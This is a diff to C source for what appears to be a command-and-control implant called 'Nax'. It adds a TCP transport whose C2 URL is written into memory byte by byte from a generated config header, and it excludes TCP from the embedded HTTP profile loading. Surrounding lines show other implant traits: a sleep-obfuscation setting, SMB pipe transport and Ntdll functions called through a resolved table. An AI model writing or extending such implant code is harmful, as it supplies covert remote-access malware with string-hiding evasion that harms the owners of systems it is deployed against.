@@ -37,6 +37,14 @@ FUNC VOID NaxInitConfig( PNAX_INSTANCE Nax ) {
     bh[6]='o'; bh[7]='n'; bh[8]='-'; bh[9]='I'; bh[10]='d'; bh[11]='\0';
 #endif
 
+    /* TCP bind port - per-byte writes from generated Config.h */
+#if NAX_TRANSPORT_PROFILE == NAX_TRANSPORT_TCP
+    {
+        volatile CHAR *u = (volatile CHAR *)Nax->Config.C2Url;
+        NAX_C2_URL_WRITE( u );
+    }
+#endif
+
     /* SMB pipe name - per-byte writes from generated Config.h */
 #if NAX_TRANSPORT_PROFILE == NAX_TRANSPORT_SMB
     {
@@ -87,8 +95,8 @@ FUNC VOID NaxInitConfig( PNAX_INSTANCE Nax ) {
 #endif
 #endif
 
-    /* Load embedded profile - HTTP only (SMB child uses raw pipe framing) */
-#if NAX_TRANSPORT_PROFILE != NAX_TRANSPORT_SMB
+    /* Load embedded profile - HTTP/Blob only (SMB/TCP use raw framing) */
+#if NAX_TRANSPORT_PROFILE != NAX_TRANSPORT_SMB && NAX_TRANSPORT_PROFILE != NAX_TRANSPORT_TCP
 #ifdef NAX_PROFILE_LEN
     {
         PBYTE prof_buf = (PBYTE)Nax->Ntdll.RtlAllocateHeap( Nax->Heap, 0, NAX_PROFILE_LEN );
@@ -109,7 +117,7 @@ FUNC VOID NaxInitConfig( PNAX_INSTANCE Nax ) {
     Nax->SmInfo.Config.SleepObf   = NAX_DEFAULT_SLEEP_OBF;
 }
 
-#if NAX_TRANSPORT_PROFILE != NAX_TRANSPORT_SMB
+#if NAX_TRANSPORT_PROFILE != NAX_TRANSPORT_SMB && NAX_TRANSPORT_PROFILE != NAX_TRANSPORT_TCP
 FUNC INT NaxApplyProfile( PNAX_INSTANCE Nax, const PBYTE body, UINT32 body_len ) {
     Nax->Config.ProfileLoaded = 0;
     return NaxDecodeProfile( body, body_len, Nax );
